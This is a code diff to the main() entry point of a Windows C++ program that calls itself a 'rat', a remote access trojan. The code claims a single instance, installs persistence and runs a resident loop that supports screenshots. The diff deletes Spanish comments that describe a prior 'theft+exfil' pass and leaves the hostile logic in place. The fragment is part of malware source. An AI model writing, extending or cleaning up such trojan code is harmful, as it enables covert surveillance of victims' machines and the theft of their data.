@@ -1,5 +1,4 @@
-
-#include <windows.h>
+﻿#include <windows.h>
 #include <gdiplus.h>
 #include <iostream>
 
@@ -12,7 +11,7 @@
 
 int main() {
     SetConsoleOutputCP(CP_UTF8);
-    bool first = ClaimRatInstance();  // false = ya hay residente
+    bool first = ClaimRatInstance();
 
     ULONG_PTR gpToken = 0;
     Gdiplus::GdiplusStartupInput gpsi;
@@ -22,14 +21,14 @@ int main() {
 
     std::cout << "[*] rat id=" << sys.user << "@" << sys.host << "\n";
     if (!first) {
-        // Lanzado por /execute (u otra via) con residente vivo:
-        // ya hizo su pasada de robo+exfil arriba, sale sin entrar al loop.
+
+
         std::cout << "[*] resident already running, single pass done\n";
         if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
         return 0;
     }
     InstallRatPersistence();
-    RunRat(sys.user, sys.host);  // no retorna (GDI+ sigue vivo para /shot)
+    RunRat(sys.user, sys.host);
     if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
     return 0;
 }
